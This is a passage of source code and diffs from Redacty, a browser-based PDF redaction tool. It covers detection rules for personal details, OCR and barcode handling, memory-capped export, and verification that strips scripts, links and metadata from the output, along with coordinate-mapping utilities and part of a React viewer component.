     // Testuser" or a bilingual card label "नाम / Name" with the name below it.
     // A short junk line between label and value (OCR reads card borders as "|") is allowed.
-    pattern: new RegExp(`(?<![A-Za-z])(?:${NAME_LABEL})(?![A-Za-z])[^\\n:]{0,20}?:?[ \\t]*(?:\\n[^A-Za-z\\n]{0,4})?\\n?[ \\t]*(${NAME_VALUE})`, 'gd'),
+    pattern: new RegExp(`(?<![A-Za-z])(?:${NAME_LABEL})(?![A-Za-z])[^\\n:]{0,20}?:?[ \\t]*(?:\\n[^A-Za-z\\n]{0,4})?\\n?[ \\t]*${TITLE}(${NAME_VALUE})`, 'gd'),
     group: 1,
     validate: (m) => {
       const words = m.toLowerCase().split(/\s+/);
@@ -1125,9 +1562,12 @@ export const RULES: Rule[] = [
   {
     category: 'address',
     // Rest of the line after an "Address" label; if the label ends its line, the next line.
-    pattern: new RegExp(`(?<![A-Za-z])(?:${ADDRESS_LABEL})(?![A-Za-z])[ \\t]*[:.-]?[ \\t]*\\n?[ \\t]*([^\\n]{8,160})`, 'gd'),
+    // Stops at a column break (a tab, see normalize.ts), so it never takes in
+    // the next column's label and value.
+    pattern: new RegExp(`(?<![A-Za-z])(?:${ADDRESS_LABEL})(?![A-Za-z])[ \\t]*[:.-]?[ \\t]*\\n?[ \\t]*([^\\n\\t]{8,160})`, 'gd'),
     group: 1,
-    validate: (m) => (/[A-Za-z]{3}/.test(m) && /\\d|,/.test(m) ? 'format-only' : null),
+    // A real address has letters and a number or a comma.
+    validate: (m) => (/[A-Za-z]{3}/.test(m) && /\d|,/.test(m) ? 'format-only' : null),
     priority: 13,
   },
   {
@@ -1382,6 +1822,7 @@ export async function ocrDetect(
       const areas = (regions ?? [{ x: 0, y: 0, width: 1, height: 1 }]).map((r) => toDisplayedRect(r, page.rotation));
       const runs: TextRun[] = [];
       for (const a of areas) {
+        if (opts.signal?.aborted) throw new DOMException('OCR cancelled', 'AbortError');
         const sx = Math.max(0, Math.floor(a.x * W));
         const sy = Math.max(0, Math.floor(a.y * H));
         const sw = Math.min(W - sx, Math.ceil(a.width * W));
@@ -1500,19 +1941,38 @@ function getReader(): Promise<Reader> {
       fireImmediately: false,
     });
     return mod;
+  }).catch((err) => {
+    // Don't keep a failed download: the next file tries again (after a dropped connection, say).
+    readerPromise = null;
+    throw err;
   });
   return readerPromise;
 }
 
 /** Downloads and starts the reader early (small: about 1 MB), so it also works if the connection drops later. */
 export async function warmBarcodeReader(): Promise<void> {
+  await readWithRetry((r) => r.readBarcodes(new ImageData(1, 1), {}));
+}
+
+/**
+ * The reader's WebAssembly file is fetched on first use, and the library
+ * remembers a failed fetch for good. So after a failure, forget it, and the
+ * next call downloads it again (a dropped connection shouldn't break QR codes
+ * for the rest of the visit).
+ */
+async function readWithRetry<T>(read: (r: Reader) => Promise<T>): Promise<T> {
   const reader = await getReader();
-  await reader.readBarcodes(new ImageData(1, 1), {});
+  try {
+    return await read(reader);
+  } catch (err) {
+    reader.purgeZXingModule();
+    readerPromise = null;
+    throw err;
+  }
 }
 
 /** Renders one page and looks for any QR code or barcode on it. */
 export async function findBarcodesOnPage(doc: PDFDocumentProxy, page: PageInfo): Promise<DetectionCandidate[]> {
-  const reader = await getReader();
   const sideways = page.rotation === 90 || page.rotation === 270;
   const [wPt, hPt] = sideways ? [page.heightPt, page.widthPt] : [page.widthPt, page.heightPt];
   const scale = Math.min(BARCODE_SCALE, BARCODE_MAX_SIDE / Math.max(wPt, hPt));
@@ -1527,7 +1987,7 @@ export async function findBarcodesOnPage(doc: PDFDocumentProxy, page: PageInfo):
     ctx.fillRect(0, 0, canvas.width, canvas.height);
     await pdfPage.render({ canvas, canvasContext: ctx, viewport, annotationMode: RENDER_ANNOTATIONS }).promise;
     const image = ctx.getImageData(0, 0, canvas.width, canvas.height);
-    const results = await reader.readBarcodes(image, { tryHarder: true, maxNumberOfSymbols: 32 });
+    const results = await readWithRetry((r) => r.readBarcodes(image, { tryHarder: true, maxNumberOfSymbols: 32 }));
     return results
       .filter((r) => r.isValid)
       .map((r, k) => {
@@ -1618,7 +2078,18 @@ export async function terminateOcr() {
  * text as possible in no particular order" (page segmentation mode 11), which
  * suits ID cards, forms and stamps better than its default column layout.
  */
-export async function recognizeWords(canvas: HTMLCanvasElement, opts: { sparse?: boolean } = {}): Promise<OcrWord[]> {
+// One engine is shared, and its reading mode is a setting on the engine, so
+// jobs run one after another: a new file's pass can never pick up the mode
+// of a pass that is still finishing.
+let queue: Promise<unknown> = Promise.resolve();
+
+export function recognizeWords(canvas: HTMLCanvasElement, opts: { sparse?: boolean } = {}): Promise<OcrWord[]> {
+  const job = queue.then(() => recognizeNow(canvas, opts));
+  queue = job.catch(() => undefined);
+  return job;
+}
+
+async function recognizeNow(canvas: HTMLCanvasElement, opts: { sparse?: boolean }): Promise<OcrWord[]> {
   const worker = await getOcrWorker();
   await worker.setParameters({ tessedit_pageseg_mode: (opts.sparse ? '11' : '3') as never });
   const { data } = await worker.recognize(canvas, {}, { blocks: true, text: false });
@@ -1668,7 +2139,27 @@ export { safeOutputName } from './outputName';
  */
 export const MAX_EXPORT_PIXELS = 16_000_000;
 
-export type ExportErrorKind = 'cancelled' | 'render-failed' | 'burn-failed' | 'verification-failed' | 'unknown';
+export type ExportErrorKind = 'cancelled' | 'too-large' | 'render-failed' | 'burn-failed' | 'verification-failed' | 'unknown';
+
+/**
+ * A ceiling for the whole document, not just one page. Freeing each canvas
+ * keeps one page small, but the finished page images add up: they sit in the
+ * new PDF, then in its saved bytes, then in the copy opened for checking and
+ * for the preview (roughly four copies at the end). So the encoded images may
+ * use at most 1/16 of the device's memory where the browser says how much
+ * there is, or a cautious fixed amount where it doesn't.
+ */
+export function exportBudgetBytes(env: { deviceMemoryGb?: number; phone?: boolean } = deviceInfo()): number {
+  const MB = 1024 * 1024;
+  if (env.deviceMemoryGb) return Math.min(512, Math.max(96, (env.deviceMemoryGb * 1024) / 16)) * MB;
+  return (env.phone ? 150 : 400) * MB;
+}
+
+function deviceInfo() {
+  const nav = typeof navigator === 'undefined' ? undefined : (navigator as Navigator & { deviceMemory?: number });
+  const phone = typeof matchMedia === 'function' && matchMedia('(pointer: coarse)').matches;
+  return { deviceMemoryGb: nav?.deviceMemory, phone };
+}
 
 export class ExportError extends Error {
   readonly kind: ExportErrorKind;
@@ -1707,6 +2198,8 @@ export interface ExportOptions {
   outputName?: string;
   signal?: AbortSignal;
   onProgress?: (p: ExportProgress) => void;
+  /** Overrides the memory ceiling (for tests). */
+  budgetBytes?: number;
 }
 
 /**
@@ -1722,6 +2215,8 @@ export async function exportRedactedPdf(o: ExportOptions): Promise<ExportResult>
   };
   const out = await createOutputDocument();
   let minDpi = Infinity;
+  const budget = o.budgetBytes ?? exportBudgetBytes();
+  let used = 0;
 
   for (let i = 0; i < o.pages.length; i++) {
     check();
@@ -1765,6 +2260,15 @@ export async function exportRedactedPdf(o: ExportOptions): Promise<ExportResult>
 
       const jpeg = await canvasToJpeg(canvas, QUALITY_JPEG[o.quality]);
       check();
+      used += jpeg.length;
+      if (used > budget) {
+        // Stop cleanly before the browser runs out of memory and reloads the tab.
+        const mb = Math.round(budget / (1024 * 1024));
+        throw new ExportError(
+          `This document is too big to export on this device in one go (the images pass ${mb} MB by page ${i + 1} of ${o.pages.length}). ${o.quality === 'high' ? 'Try Balanced quality, or ' : 'Try '}leaving some pages out and exporting in parts.`,
+          'too-large',
+        );
+      }
       await addImagePage(out, jpeg, wPt, hPt);
     } finally {
       // Release pixel memory immediately; on phones this is what keeps
@@ -1779,7 +2283,14 @@ export async function exportRedactedPdf(o: ExportOptions): Promise<ExportResult>
   check();
 
   o.onProgress?.({ phase: 'verifying', done: o.pages.length, total: o.pages.length });
-  const verification = await verifyOutput(bytes, o.pages, o.sourcePages);
+  let verification;
+  try {
+    verification = await verifyOutput(bytes, o.pages, o.sourcePages, o.signal);
+  } catch (err) {
+    check(); // cancelled while checking: report it as a cancel, never a result
+    throw err;
+  }
+  check();
   if (!verification.passed) {
     const failed = verification.checks.filter((c) => !c.passed).map((c) => c.label).join('; ');
     throw new ExportError(`The redacted file failed its safety checks: ${failed}`, 'verification-failed');
@@ -1925,22 +2436,43 @@ const FORBIDDEN_STRUCTURES: [string, string][] = [
   ['/Metadata', 'XMP metadata'],
   ['/OpenAction', 'automatic actions'],
   ['/Font', 'fonts (text)'],
+  ['/ObjStm', 'compressed object streams (could hide any of the above)'],
+  ['/XFA', 'form fields'],
+  ['/RichMedia', 'embedded media'],
+  ['/Launch', 'actions'],
+  ['/URI', 'links'],
+  ['/GoToR', 'links'],
+  ['/SubmitForm', 'form actions'],
 ];
 
-/** Removes the contents of every stream...endstream block (image data). */
+/**
+ * Removes the contents of every stream...endstream block (image data). The
+ * end marker needn't follow a line break; if image bytes happen to contain
+ * "endstream", the rest is scanned as structure, which can only make the
+ * check stricter, never looser.
+ */
 export function withoutStreams(raw: string): string {
-  return raw.replace(/stream\r?\n[\s\S]*?\r?\nendstream/g, 'stream endstream');
+  return raw.replace(/stream\r?\n[\s\S]*?endstream/g, 'stream endstream');
+}
+
+/** Turns escaped name characters back into letters (/J#53 is /JS), so they can't hide a key. */
+export function decodeNames(raw: string): string {
+  return raw.replace(/#([0-9A-Fa-f]{2})/g, (_, h: string) => String.fromCharCode(parseInt(h, 16)));
 }
 
 const ALLOWED_INFO_KEYS = new Set(['Producer']);
 
-export async function verifyOutput(bytes: Uint8Array, pages: ExportPage[], sourcePages: PageInfo[]): Promise<VerificationResult> {
+export async function verifyOutput(bytes: Uint8Array, pages: ExportPage[], sourcePages: PageInfo[], signal?: AbortSignal): Promise<VerificationResult> {
   const checks: VerificationCheck[] = [];
+  const stopIfCancelled = () => {
+    if (signal?.aborted) throw new DOMException('Export cancelled', 'AbortError');
+  };
   let opened;
   try {
-    opened = await openPdf(bytes, { fileName: 'output.pdf' });
+    opened = await openPdf(bytes, { fileName: 'output.pdf', signal });
     checks.push({ id: 'opens', label: 'The redacted PDF opens correctly', passed: true });
   } catch (err) {
+    stopIfCancelled(); // a cancel is a cancel, not a failed check
     checks.push({ id: 'opens', label: 'The redacted PDF opens correctly', passed: false, detail: String(err) });
     return { passed: false, checks };
   }
@@ -1966,12 +2498,16 @@ export async function verifyOutput(bytes: Uint8Array, pages: ExportPage[], sourc
     checks.push({ id: 'page-sizes', label: 'Page sizes and orientation match the original', passed: sizesOk });
 
     let textChars = 0;
+    let annotations = 0;
     for (let i = 1; i <= proxy.numPages; i++) {
+      stopIfCancelled();
       const page = await proxy.getPage(i);
       const content = await page.getTextContent();
       for (const item of content.items) if ('str' in item) textChars += item.str.replace(/\s/g, '').length;
+      annotations += (await page.getAnnotations()).length;
       page.cleanup();
     }
+    stopIfCancelled();
     checks.push({
       id: 'no-text',
       label: 'No searchable or copyable text remains',
@@ -1983,18 +2519,32 @@ export async function verifyOutput(bytes: Uint8Array, pages: ExportPage[], sourc
     const extraKeys = Object.keys(info).filter(
       (k) => !ALLOWED_INFO_KEYS.has(k) && !['PDFFormatVersion', 'Language', 'EncryptFilterName', 'IsLinearized', 'IsAcroFormPresent', 'IsXFAPresent', 'IsCollectionPresent', 'IsSignaturesPresent'].includes(k),
     );
-    const metaOk = extraKeys.length === 0 && !metadata && info.Producer === 'Redacty';
+    // PDF.js reports these flags on every file; they must all be off.
+    const flagged = ['IsAcroFormPresent', 'IsXFAPresent', 'IsCollectionPresent', 'IsSignaturesPresent', 'EncryptFilterName'].filter((k) => !!info[k]);
+    const metaOk = extraKeys.length === 0 && flagged.length === 0 && !metadata && info.Producer === 'Redacty';
     checks.push({
       id: 'no-metadata',
       label: 'Original document details (title, author, dates, XMP) were not carried over',
       passed: metaOk,
-      detail: metaOk ? undefined : `Unexpected: ${extraKeys.join(', ') || 'XMP metadata'}`,
+      detail: metaOk ? undefined : `Unexpected: ${[...extraKeys, ...flagged].join(', ') || 'XMP metadata'}`,
     });
 
     // Look only at the PDF's structure, not inside image data: compressed
     // image bytes are random and can contain "/JS" by pure chance.
-    const raw = withoutStreams(new TextDecoder('latin1').decode(bytes));
+    // Two independent looks: a scan of the file's own bytes, and PDF.js's
+    // parsed view (attachments, scripts, bookmarks, annotations, forms).
+    const raw = decodeNames(withoutStreams(new TextDecoder('latin1').decode(bytes)));
     const found = FORBIDDEN_STRUCTURES.filter(([key]) => new RegExp(`${key.replace('/', '\\/')}(?![A-Za-z])`).test(raw)).map(([, label]) => label);
+    const attachments = await proxy.getAttachments();
+    if (attachments && Object.keys(attachments).length) found.push('attachments');
+    const scripts = await proxy.getJSActions();
+    if (scripts && Object.keys(scripts).length) found.push('JavaScript');
+    const outline = await proxy.getOutline();
+    if (outline && outline.length) found.push('bookmarks');
+    if (annotations) found.push('annotations');
+    const fields = await proxy.getFieldObjects();
+    if (fields && Object.keys(fields).length) found.push('form fields');
+    stopIfCancelled();
     checks.push({
       id: 'no-active-content',
       label: 'No annotations, form fields, attachments, scripts, bookmarks or fonts',
@@ -2014,15 +2564,16 @@ export async function verifyOutput(bytes: Uint8Array, pages: ExportPage[], sourc
 import { findMatches } from '../detect/match';
 
 /**
- * The output file's name. File names often carry the very details being
- * redacted ("Asha_PAN_ABCPT1234Q.pdf"), so if the same detection rules find
- * anything in the name, we use a neutral name instead.
+ * The redacted file's name. The original's name is not reused: names often
+ * carry the very details being hidden ("Asha_Mehta_PAN_ABCPT1234Q.pdf"), and
+ * a plain personal name can't be spotted by pattern rules. People can rename
+ * it in the export dialog, which warns if the new name looks private.
  */
-export function safeOutputName(original: string): string {
-  const base = original.replace(/\.pdf$/i, '');
-  const spaced = base.replace(/[_]+/g, ' ');
-  if (findMatches(spaced).length > 0 || findMatches(base).length > 0) return 'redacted-document.pdf';
-  return `${plain(base) || 'document'}-redacted.pdf`;
+export const DEFAULT_OUTPUT_NAME = 'redacted-document.pdf';
+
+/** Kept for callers that pass the original name; it is deliberately ignored. */
+export function safeOutputName(_original?: string): string {
+  return DEFAULT_OUTPUT_NAME;
 }
 
 /** Keeps it a plain, portable file name. */
@@ -2034,13 +2585,1595 @@ function plain(name: string): string {
 /** A name typed by the person: made safe for every system, always ending in .pdf. */
 export function tidyFileName(typed: string): string {
   const base = plain(typed.trim().replace(/\.pdf$/i, ''));
-  return `${base || 'redacted-document'}.pdf`;
+  return base ? `${base}.pdf` : DEFAULT_OUTPUT_NAME;
 }
 
-/** True if the name seems to contain a detail the rules would flag (a PAN, a phone number…). */
+/**
+ * True if the name seems to contain a detail the rules would flag (a PAN, a
+ * phone number…). File names join words with _ and -, and many rules refuse a
+ * number that touches a hyphen, so the name is also checked with both turned
+ * into spaces.
+ */
 export function nameLooksPrivate(name: string): boolean {
   const base = name.replace(/\.pdf$/i, '');
-  return findMatches(base).length > 0 || findMatches(base.replace(/_+/g, ' ')).length > 0;
+  return [base, base.replace(/_+/g, ' '), base.replace(/[_-]+/g, ' ')].some((v) => findMatches(v).length > 0);
+}
+```
+
+## `src/geometry/coords.ts`
+
+```ts
+/**
+ * Coordinate transformations: the most safety-critical maths in Redacty.
+ * A box that ends up a few points away from where the user drew it is a
+ * silent leak, so every function here is small, pure and unit tested.
+ *
+ * Four coordinate spaces:
+ *
+ * 1. PDF user space: points (1/72 inch), origin BOTTOM-left, y grows UP,
+ *    possibly offset (a page's visible area can start at e.g. x = 36).
+ *    This is what PDF.js text extraction reports (Phase 4).
+ * 2. Normalised unrotated (STORED): fractions 0..1, origin top-left, y down,
+ *    on the page as stored, before /Rotate.
+ * 3. Normalised displayed: fractions 0..1 of the page as the user sees it,
+ *    after /Rotate. This is what the pointer gives us on screen.
+ * 4. Pixels: displayed space multiplied by a canvas or CSS size. Never stored.
+ *
+ * Zoom, scrolling, window size and device pixel ratio all live in step 4 only,
+ * which is why none of them can move a stored box.
+ */
+import type { NormalizedRect } from '../types/redaction';
+import type { PageInfo, Rotation } from '../types/pdf';
+
+export interface Point {
+  x: number;
+  y: number;
+}
+
+/**
+ * Unrotated -> displayed, for a page rotated clockwise by `rotation` degrees
+ * (PDF /Rotate is clockwise). Example for 90 degrees: the stored top-left
+ * corner (0,0) ends up at the displayed top-right corner (1,0).
+ */
+export function toDisplayedPoint(p: Point, rotation: Rotation): Point {
+  switch (rotation) {
+    case 0:
+      return { x: p.x, y: p.y };
+    case 90:
+      return { x: 1 - p.y, y: p.x };
+    case 180:
+      return { x: 1 - p.x, y: 1 - p.y };
+    case 270:
+      return { x: p.y, y: 1 - p.x };
+  }
+}
+
+/** Displayed -> unrotated. The exact inverse of toDisplayedPoint. */
+export function toUnrotatedPoint(p: Point, rotation: Rotation): Point {
+  switch (rotation) {
+    case 0:
+      return { x: p.x, y: p.y };
+    case 90:
+      return { x: p.y, y: 1 - p.x };
+    case 180:
+      return { x: 1 - p.x, y: 1 - p.y };
+    case 270:
+      return { x: 1 - p.y, y: p.x };
+  }
+}
+
+/** Builds a rect from any two opposite corners (the user may drag in any direction). */
+export function rectFromPoints(a: Point, b: Point): NormalizedRect {
+  const x = Math.min(a.x, b.x);
+  const y = Math.min(a.y, b.y);
+  return { x, y, width: Math.abs(a.x - b.x), height: Math.abs(a.y - b.y) };
+}
+
+function mapRect(r: NormalizedRect, map: (p: Point) => Point): NormalizedRect {
+  return rectFromPoints(map({ x: r.x, y: r.y }), map({ x: r.x + r.width, y: r.y + r.height }));
+}
+
+export const toDisplayedRect = (r: NormalizedRect, rotation: Rotation) => mapRect(r, (p) => toDisplayedPoint(p, rotation));
+export const toUnrotatedRect = (r: NormalizedRect, rotation: Rotation) => mapRect(r, (p) => toUnrotatedPoint(p, rotation));
+
+/** Keeps a rect inside the page (a drag can end outside it). */
+export function clampRect(r: NormalizedRect): NormalizedRect {
+  const x1 = Math.max(0, Math.min(1, r.x));
+  const y1 = Math.max(0, Math.min(1, r.y));
+  const x2 = Math.max(0, Math.min(1, r.x + r.width));
+  const y2 = Math.max(0, Math.min(1, r.y + r.height));
+  return { x: x1, y: y1, width: x2 - x1, height: y2 - y1 };
+}
+
+/**
+ * Screen pointer position -> normalised displayed point.
+ * `box` is the page element's on-screen rectangle (getBoundingClientRect),
+ * which already accounts for zoom and scrolling. Device pixel ratio does not
+ * matter here because both values are in CSS pixels.
+ */
+export function clientToDisplayed(clientX: number, clientY: number, box: { left: number; top: number; width: number; height: number }): Point {
+  return { x: (clientX - box.left) / box.width, y: (clientY - box.top) / box.height };
+}
+
+/**
+ * PDF user-space rectangle (as reported by PDF.js for text, origin bottom-left)
+ * -> normalised unrotated rect. `view` is the page's visible box [x1, y1, x2, y2].
+ */
+export function pdfRectToNormalized(
+  pdf: { left: number; bottom: number; right: number; top: number },
+  view: [number, number, number, number],
+): NormalizedRect {
+  const [vx1, vy1, vx2, vy2] = view;
+  const w = vx2 - vx1;
+  const h = vy2 - vy1;
+  return rectFromPoints(
+    { x: (pdf.left - vx1) / w, y: (vy2 - pdf.top) / h },
+    { x: (pdf.right - vx1) / w, y: (vy2 - pdf.bottom) / h },
+  );
+}
+
+/**
+ * Stored rect -> pixel rect on a canvas rendered with the page's rotation
+ * applied, `scale` canvas pixels per PDF point. This is how export (Phase 5)
+ * will know exactly which pixels to paint black.
+ */
+export function toCanvasPixels(r: NormalizedRect, page: PageInfo, scale: number): NormalizedRect {
+  const sideways = page.rotation === 90 || page.rotation === 270;
+  const w = (sideways ? page.heightPt : page.widthPt) * scale;
+  const h = (sideways ? page.widthPt : page.heightPt) * scale;
+  const d = toDisplayedRect(r, page.rotation);
+  return { x: d.x * w, y: d.y * h, width: d.width * w, height: d.height * h };
+}
+```
+
+## `src/ui/components/Viewer.tsx`
+
+```tsx
+import { useEffect, useMemo, useReducer, useRef, useState } from 'react';
+import { newId } from '../../lib/newId';
+import { isOpeningExternalApp } from '../../lib/leaveGuard';
+import type { OpenedPdf } from '../../pdf/load';
+import { displayedSizePt, fitWidthScale } from '../../geometry/viewport';
+import { initialViewerState, viewerReducer } from '../../state/viewerReducer';
+import { MAX_ZOOM, MIN_ZOOM } from '../../lib/limits';
+import { PageView } from './PageView';
+import { RedactionLayer } from './RedactionLayer';
+import { SuggestionsPanel, type CandidateStatus, type OcrState } from './SuggestionsPanel';
+import { ocrDetect, type OcrTarget } from '../../detect/ocrScan';
+import { getOcrWorker } from '../../ocr/ocr';
+import { useScan } from '../../state/useScan';
+import { useBarcodeScan } from '../../state/useBarcodeScan';
+import { imageCandidates } from '../../detect/imageCandidates';
+import { withoutDuplicates } from '../../detect/dedupe';
+import { ExportDialog } from './ExportDialog';
+import { OutputPreview } from './OutputPreview';
+import type { ExportProgress, ExportQuality, ExportResult } from '../../types/export';
+import type { DetectionCandidate } from '../../types/detection';
+import {
+  boxesOnPage,
+  canRedo,
+  canUndo,
+  effectiveRotation,
+  initialRedactionState,
+  NO_EDIT,
+  redactionReducer,
+} from '../../state/redactionReducer';
+import { RememberSetting } from './RememberSetting';
+import { loadWork, purgeExpired, rememberEnabled, saveWork, type SavedWork } from '../../state/rememberBoxes';
+import { Thumbnails } from './Thumbnails';
+import { ConfirmDialog } from './ConfirmDialog';
+import { btn } from '../kit';
+import { Icon, type IconName } from '../Icon';
+import { Wordmark } from '../brand/Wordmark';
+
+interface Props {
+  doc: OpenedPdf;
+  onClose: () => void;
+  onPrivacy: () => void;
+}
+
+type Confirm = 'clearAll' | 'close' | null;
+type Sheet = 'pages' | 'findings' | null;
+
+/** Widest a page gets at 100% zoom on large screens, in CSS pixels. */
+const MAX_FIT_WIDTH = 880;
+const SIDE_PADDING = 16;
+
+/**
+ * Scrollable, zoomable column of pages.
+ *
+ * Responsive sizing: a ResizeObserver measures the available width; "fit width"
+ * is recomputed on every resize, and zoom is applied on top of it. Page sizes are
+ * derived, never stored, so rotating a phone just re-lays-out the pages.
+ */
+export function Viewer({ doc, onClose, onPrivacy }: Props) {
+  const { info, proxy } = doc;
+  const [viewer, dispatch] = useReducer(viewerReducer, { ...initialViewerState, pageCount: info.pageCount });
+  const scroller = useRef<HTMLDivElement>(null);
+  const [availableWidth, setAvailableWidth] = useState(0);
+  const pageRefs = useRef<(HTMLDivElement | null)[]>([]);
+  const scrollingToPage = useRef(false);
+  const [redactions, edit] = useReducer(redactionReducer, initialRedactionState);
+  // Mouse users start in draw mode. Touch users start in scroll mode, because
+  // in draw mode a finger drag draws instead of scrolling.
+  const [drawMode, setDrawMode] = useState(() => window.matchMedia?.('(pointer: fine)').matches ?? true);
+  // Side panels start open where there's room. On phones they are bottom sheets.
+  const [thumbsOpen, setThumbsOpen] = useState(() => window.innerWidth >= 1024);
+  const [panelOpen, setPanelOpen] = useState(() => window.innerWidth >= 1024);
+  const [sheet, setSheet] = useState<Sheet>(null);
+  const [confirm, setConfirm] = useState<Confirm>(null);
+
+  // "Remember my boxes" (opt-in): offer to bring back earlier work on this file.
+  const [remember, setRemember] = useState(() => rememberEnabled());
+  const [savedWork, setSavedWork] = useState<SavedWork | null>(() => {
+    purgeExpired();
+    return rememberEnabled() && info.fingerprint ? loadWork(info.fingerprint, info.pageCount) : null;
+  });
+  // The fingerprint is only worked out when Remember is on. If it's switched
+  // on after opening, work it out from the open file now.
+  const [fingerprint, setFingerprint] = useState(info.fingerprint);
+  useEffect(() => {
+    if (!remember || fingerprint) return;
+    let live = true;
+    void doc.proxy
+      .getData()
+      .then((bytes) => import('../../pdf/load').then((m) => m.fingerprintOf(bytes)))
+      .then((fp) => live && setFingerprint(fp));
+    return () => {
+      live = false;
+    };
+  }, [remember, fingerprint, doc.proxy]);
+  useEffect(() => {
+    if (!remember || !fingerprint || savedWork) return;
+    saveWork(fingerprint, { pageCount: info.pageCount, boxes: redactions.present.boxes, pages: { ...redactions.present.pages } });
+  }, [remember, fingerprint, info.pageCount, redactions.present, savedWork]);
+
+  // Pages as shown and exported: the user's turns are added to each page's
+  // own rotation. Boxes are stored unrotated, so turning never moves them
+  // relative to the content underneath.
+  const pageEdits = redactions.present.pages;
+  const pages = useMemo(
+    () => info.pages.map((p) => ({ ...p, rotation: effectiveRotation(p.rotation, pageEdits[p.index] ?? NO_EDIT) })),
+    [info.pages, pageEdits],
+  );
+  const isRemoved = (i: number) => (pageEdits[i] ?? NO_EDIT).removed;
+  const keptPages = pages.filter((p) => !isRemoved(p.index));
+
+  // Automatic suggestions. A suggestion counts as accepted while any box made
+  // from it exists, so undo/redo and deleting boxes keep the panel in sync.
+  const scan = useScan(proxy);
+  const [rejected, setRejected] = useState<Set<string>>(() => new Set());
+  // The finding the user just jumped to pulses so it's easy to spot.
+  const [highlightId, setHighlightId] = useState<string | null>(null);
+  const highlightTimer = useRef<number | undefined>(undefined);
+  useEffect(() => () => window.clearTimeout(highlightTimer.current), []);
+  const acceptedIds = new Set(redactions.present.boxes.flatMap((b) => (b.detectionId ? [b.detectionId] : [])));
+  const statusOf = (c: DetectionCandidate): CandidateStatus =>
+    acceptedIds.has(c.id) ? 'accepted' : rejected.has(c.id) ? 'rejected' : 'pending';
+  const [ocr, setOcr] = useState<OcrState>({ status: 'idle' });
+  const [ocrCandidates, setOcrCandidates] = useState<DetectionCandidate[]>([]);
+  const barcodes = useBarcodeScan(proxy, info.pages, scan.status === 'done');
+  const barcodeCandidates = barcodes.status === 'waiting' ? [] : barcodes.found;
+  const candidates =
+    scan.status === 'done'
+      ? [
+          ...scan.result.candidates,
+          ...ocrCandidates,
+          ...barcodeCandidates,
+          ...(barcodes.status === 'done' || barcodes.status === 'partial' || barcodes.status === 'error'
+            ? imageCandidates(scan.result.pageText, scan.result.imageRegions, barcodeCandidates)
+            : []),
+        ]
+      : [];
+  const uncheckedImages = (pageIndex: number) =>
+    scan.status === 'done' && ocr.status !== 'done' && scan.result.pageText[pageIndex] === 'has-text'
+      ? scan.result.imageRegions[pageIndex] ?? []
+      : [];
+
+  // Latest finds, for de-duplicating results that arrive after an await.
+  const known = useRef<DetectionCandidate[]>([]);
+  useEffect(() => {
+    known.current = candidates;
+  });
+
+  /**
+   * Reads text inside images. Runs by itself once the quick text check is done
+   * (only for pages that are scans or have images). `deep` is the "Missed
+   * something?" pass: every page, read as a picture, in the engine's sparse
+   * mode that suits cards and forms. Anything already listed is skipped.
+   */
+  // Closing the file stops any reading still in progress (between pages).
+  const ocrAbort = useRef<AbortController | null>(null);
+  useEffect(() => () => ocrAbort.current?.abort(), []);
+
+  async function runOcr(deep = false) {
+    if (scan.status !== 'done') return;
+    const targets: OcrTarget[] = [];
+    scan.result.pageText.forEach((status, i) => {
+      // Pages as turned by the person, so turning a sideways scan upright helps the reader.
+      if (deep || status !== 'has-text') targets.push({ page: pages[i] });
+      else if (scan.result.imageRegions[i]?.length) targets.push({ page: pages[i], regions: scan.result.imageRegions[i] });
+    });
+    if (targets.length === 0) return;
+    const areas = targets.reduce((n, t) => n + (t.regions?.length ?? 1), 0);
+    ocrAbort.current?.abort();
+    const controller = new AbortController();
+    ocrAbort.current = controller;
+    try {
+      setOcr({ status: 'running', done: 0, total: targets.length, loadingEngine: true, deep });
+      await getOcrWorker();
+      const found = await ocrDetect(proxy, targets, {
+        deep,
+        signal: controller.signal,
+        onProgress: (done, total) => setOcr({ status: 'running', done, total, loadingEngine: false, deep }),
+      });
+      // Whole-image suggestions are left out of the comparison: the details
+      // found inside an image are what replaces them.
+      const fresh = withoutDuplicates(found, known.current.filter((c) => c.category !== 'image'));
+      setOcrCandidates((prev) => [...prev, ...fresh]);
+      if (controller.signal.aborted) return;
+      setOcr({ status: 'done', found: fresh.length, areas, deep });
+    } catch (err) {
+      if (controller.signal.aborted) return;
+      const message = err instanceof Error ? err.message : 'unknown error';
+      // A reader that never downloaded can't load offline; say that plainly.
+      const offline = !navigator.onLine || /fetch|network|import/i.test(message);
+      setOcr({ status: 'error', message, offline, deep });
+    }
+  }
+
+  // The first image pass starts on its own, after the text check and the QR
+  // code check, so the person doesn't have to ask (and doesn't box by hand
+  // what the reader would have found).
+  const autoOcrStarted = useRef(false);
+  const barcodesSettled = barcodes.status === 'done' || barcodes.status === 'partial' || barcodes.status === 'error';
+  useEffect(() => {
+    if (autoOcrStarted.current || scan.status !== 'done' || !barcodesSettled) return;
+    autoOcrStarted.current = true;
+    void runOcr();
+    // runOcr reads the latest scan through its closure; it should only fire once.
+    // eslint-disable-next-line react-hooks/exhaustive-deps
+  }, [scan.status, barcodesSettled]);
+
+  const pendingCount = candidates.filter((c) => statusOf(c) === 'pending').length;
+
+  // Export state. The result lives only in memory until the user downloads it.
+  const [exportOpen, setExportOpen] = useState(false);
+  const [exportProgress, setExportProgress] = useState<ExportProgress | null>(null);
+  const [exportError, setExportError] = useState<string | null>(null);
+  const [exportResult, setExportResult] = useState<ExportResult | null>(null);
+  const exportAbort = useRef<AbortController | null>(null);
+
+  async function startExport(quality: ExportQuality, outputName?: string) {
+    const controller = new AbortController();
+    exportAbort.current = controller;
+    setExportError(null);
+    setExportProgress({ phase: 'rendering', done: 0, total: info.pageCount });
+    try {
+      // The PDF writer is only needed at export, so it's downloaded then.
+      const { exportRedactedPdf } = await import('../../export/exportPipeline');
+      const result = await exportRedactedPdf({
+        proxy,
+        sourcePages: info.pages,
+        pages: keptPages.map((p) => ({ index: p.index, rotation: p.rotation })),
+        boxes: redactions.present.boxes,
+        quality,
+        fileName: info.fileName,
+        outputName,
+        signal: controller.signal,
+        onProgress: setExportProgress,
+      });
+      setExportResult(result);
+      setExportOpen(false);
+      setExportProgress(null);
+    } catch (err) {
+      if ((err as { kind?: string } | null)?.kind === 'cancelled') {
+        setExportProgress(null);
+        setExportOpen(false);
+        return;
+      }
+      setExportError(err instanceof Error ? err.message : 'Export failed.');
+    } finally {
+      exportAbort.current = null;
+    }
+  }
+
+  function closeExport() {
+    exportAbort.current?.abort();
+    setExportOpen(false);
+    setExportProgress(null);
+    setExportError(null);
+  }
+
